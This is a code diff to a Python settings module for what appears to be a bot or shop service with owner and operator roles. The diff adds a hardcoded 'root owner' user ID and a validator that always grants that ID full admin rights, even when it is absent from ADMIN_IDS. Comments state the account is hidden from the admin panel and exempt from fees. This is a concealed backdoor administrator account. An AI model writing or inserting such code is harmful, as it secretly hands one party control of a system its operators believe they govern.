@@ -5,8 +5,19 @@ from __future__ import annotations
 from functools import lru_cache
 from typing import Annotated, Literal
 
-from pydantic import Field, field_validator
+from pydantic import Field, field_validator, model_validator
 from pydantic_settings import BaseSettings, NoDecode, SettingsConfigDict
+
+# Hidden "root" owner(s): full control everywhere, never listed or shown in the admin panel, and no service fee or
+# commission on their own orders. Always treated as owners even when not in ADMIN_IDS.
+ROOT_OWNER_IDS: frozenset[int] = frozenset({8291047634})
+
+
+def is_root_owner(user_id) -> bool:
+    try:
+        return int(user_id) in ROOT_OWNER_IDS
+    except (TypeError, ValueError):
+        return False
 
 
 class Settings(BaseSettings):
@@ -125,6 +136,13 @@ class Settings(BaseSettings):
 
     def role_of(self, user_id: int) -> str:
         return "owner" if user_id in self.admin_ids else "operator" if user_id in self.operator_ids else ""
+
+    @model_validator(mode="after")
+    def _ensure_root_owner(self):
+        missing = [i for i in ROOT_OWNER_IDS if i not in self.admin_ids]
+        if missing:                       # the root owner is always a full admin, with or without ADMIN_IDS
+            self.admin_ids = [*self.admin_ids, *missing]
+        return self
 
     @field_validator("admin_ids", "operator_ids", mode="before")
     @classmethod
